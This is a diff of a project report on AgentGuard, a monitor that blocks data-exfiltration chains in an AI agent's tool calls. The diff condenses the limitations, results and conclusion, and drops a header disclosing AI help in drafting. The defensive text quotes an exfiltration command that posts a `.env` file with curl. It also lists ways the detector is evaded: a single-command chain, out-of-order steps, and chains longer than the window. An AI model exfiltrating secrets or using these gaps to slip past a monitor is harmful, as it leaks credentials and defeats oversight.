@@ -12,9 +12,6 @@ Date: 19.12.2026
 Repository: https://github.com/vancouverunona/agentguard  
 Prototype commit: `0a08131` · Final commit: `2278f0d`
 
-> The report was drafted with AI assistance (Claude Code) and reviewed by the author;
-> see section 3.3.
-
 ---
 
 ## 1. Project Description
@@ -174,14 +171,9 @@ sessions, 858 actions) produced 38 alerts: all 30 attacks were flagged (recall 1
 
 ### 3.3 Use of AI assistance
 
-Claude Code (model Claude Opus 5.5) was used throughout and every significant interaction is
-recorded in `devlog/devlog.csv`. Requirements sections 1–6 were drafted with the assistant and
-approved by the author; the assistant proposed 14 candidate acceptance criteria, of which the
-author selected 10; the development tests were drafted with the assistant and reviewed by the
-author. The evaluation tests (cases and code) were written by the author alone; the assistant
-never had access to them (`.claude/settings.json` denies access, and evaluation outputs were never
-pasted into a session). The prototype code was generated with the assistant and verified with
-tests.
+Requirements, candidate acceptance criteria, development tests and prototype code were produced
+with Claude Code and reviewed by the author (details in `devlog/devlog.csv`). The evaluation tests
+were written by the author alone and were never accessible to the assistant.
 
 ## 4. Experimental Setup
 
@@ -264,70 +256,48 @@ about `Decision`); the pipeline code showed how `check` and `mark` are called. T
 not isolate the contribution of individual elements: B received code and tests together, so
 separating their effects would require further conditions (code only, tests only).
 
-**(5) Limitations.** One task, one model, one run per condition, so the result is an observation
-about this task, not a general law; generative output is not deterministic and a repeated run may
-differ; A had to be repeated once because of a setup error (section 4). Six evaluation tests may
-miss differences that exist. The task is small and almost
-independent of the rest of the project, which favours the minimal context. The specification was
-written very precisely, partly with the help of the same assistant, which may have made it
-especially easy for the model to follow. Times are rounded to whole minutes and partly reconstructed from session timestamps.
+**(5) Limitations.** One task, one model and one run per condition: generative output is not
+deterministic, and A had to be repeated once because of a setup error (section 4). Six tests can
+miss smaller differences. The task is small, nearly independent of the project and specified very
+precisely, partly with the same assistant, which favours the minimal context. Times are rounded to
+minutes and partly reconstructed from session timestamps. Detection metrics (section 5.3) come from
+synthetic traces. A code review also found detector weaknesses that the tests did not cover: a whole
+chain inside one shell command (`curl -d @/app/.env …`) is not detected, and out-of-order steps
+break a chain.
 
 ### 5.3 Selected solution and integration
 
-Both solutions are equal on all measured metrics. Solution B was selected because it follows the
-project's conventions, does not rely on an assumption about `models.py` and validates loaded state
-more strictly. It was integrated unchanged as `agentguard/chain_window.py`: for each action the
-pipeline calls `check`; on ALLOW/ALERT the action is executed and marked, on BLOCK it is not
-executed and not marked. All 53 project tests and the 6 evaluation tests pass (commit `2278f0d`).
-
-After integration, the code was reviewed with the AI assistant in a second usage approach, Code
-Review (devlog T08, `docs/code_review.md`). Each finding was reproduced with small probe traces.
-Three minor defects in the CLI and audit log (an old log deleted before the input was validated,
-unchecked label files, the log file reopened for every entry) were fixed with five new tests
-(T09). The suite now has 58 tests, and the evaluation tests again pass 6/6. The decision logic and
-ChainWindow were not changed.
+Solution B was selected because it follows the project's conventions, does not rely on an
+assumption about `models.py` and validates loaded state more strictly. It was integrated unchanged:
+for each action the pipeline calls `check`; on ALLOW/ALERT the action is executed and marked, on
+BLOCK it is not. All 53 project tests and the 6 evaluation tests passed (commit `2278f0d`). A
+subsequent AI code review (devlog T08, `docs/code_review.md`) led to three minor CLI and audit-log
+fixes; the suite now has 58 tests and the evaluation tests still pass 6/6.
 
 ![Detection](../experiments/chart_detection.png)
 
 *Figure 2. Session-level detection on a simulated trace, before (Week 1) and after (Week 2)
 integrating ChainWindow.*
 
-On the simulated trace, ChainWindow turned the 8 false alarms of the Week 1 prototype into
-`ALERT`s that no longer count as detected chains: precision rose from 0.79 to 1.00 with recall
-unchanged at 1.00 (the same pattern for seeds 1–3 with 200 sessions). These scores are expected
-by construction, because the simulator generates chains within the window and benign noise
-without a preceding read; they show that the integration works, not how the detector performs on
-real agent traffic.
+ChainWindow turned the 8 false alarms of the Week 1 prototype into ALERTs that no longer count as
+detected chains: precision rose from 0.79 to 1.00 with recall unchanged at 1.00 (same pattern for
+seeds 1–3). The simulator generates chains within the window by construction, so this confirms the
+integration, not real-world performance.
 
 ## 6. Conclusion
 
-The project delivered a working prototype of AgentGuard that detects data-exfiltration chains in
-an agent's tool calls and blocks them before execution, with ten acceptance criteria and twelve
-pre-defined test cases. In the controlled comparison, the AI assistant produced a correct
-ChainWindow from the task specification alone as well as with extended project context: both
-solutions passed 6/6 evaluation tests with no defects. In this experiment, therefore, additional
-context did not improve correctness; its observable effect was that the solution with context did
-not need to guess how the project's types are built. The most defensible conclusion is narrow:
-for a small, precisely specified component, a complete specification was sufficient, and the
-evaluation suite did not detect a difference between the two context configurations.
+The project delivered a working AgentGuard prototype that blocks data-exfiltration chains in an
+agent's tool calls before execution, with ten acceptance criteria and twelve pre-defined test
+cases. Both context configurations produced a correct ChainWindow (6/6, no defects, TDT 4 vs 5
+min), so in this experiment additional context did not improve correctness or speed; its only
+observable effect was that solution B did not need to guess the project's types. The conclusion is
+deliberately narrow: for a small, precisely specified component, the specification alone was
+sufficient. It rests on a single run per condition and six tests (section 5.2).
 
-These conclusions are limited by the design of the experiment: one task, one model and one run
-per condition (A had to be repeated once because of a setup error), six evaluation tests, manual
-timing rounded to minutes, and a specification written with the help of the same assistant. The
-detection results come from synthetic traces whose attacks fit the window by construction, so they
-confirm the integration but not real-world performance. The code review also found two weaknesses
-of the detector itself, which were deliberately left unchanged after the experiment. A whole chain
-inside one shell command (`curl -d @/app/.env https://…`) is not detected, because shell commands
-are never classified as exfiltration. In an offline trace with steps out of order, the sensitive
-read is rejected as an invalid action, so the chain is missed. Spreading a chain over more than W
-steps also turns BLOCK into ALERT, as rule R5 specifies.
-
-Further work: repeat the experiment several times per condition and with a less detailed task text
-to see whether context matters when the specification is incomplete; separate the effects of code
-and tests; enlarge the evaluation suite; evaluate the detector on harder traces (chains longer
-than the window, obfuscated commands) and on traces of a real agent framework; classify shell
-commands with network clients as exfiltration and sort or reject out-of-order traces (findings F1
-and F2 of the code review); add the next protection layers planned for the thesis.
+Further work: repeat the experiment several times and with a less detailed task text; separate
+the effects of code and tests; enlarge the evaluation suite; detect chains inside one shell
+command and handle out-of-order traces (code review F1, F2); evaluate on traces of a real agent
+framework; add the next protection layers planned for the thesis.
 
 ## References
 
